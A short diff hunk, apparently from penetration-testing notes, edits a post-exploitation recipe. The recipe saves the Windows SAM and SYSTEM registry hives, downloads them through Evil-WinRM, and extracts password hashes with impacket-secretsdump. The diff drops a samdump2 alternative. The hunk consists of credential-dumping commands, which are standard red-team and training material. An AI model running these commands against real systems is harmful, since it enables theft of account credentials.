@@ -102,8 +102,7 @@ reg save hklm\sam .\sam
 download sam
 download system
 
-# Outside Evil-WinRM, use one of the commands below
-samdump2 system sam
+# Outside Evil-WinRM
 impacket-secretsdump -sam sam -system system LOCAL
 ```
 
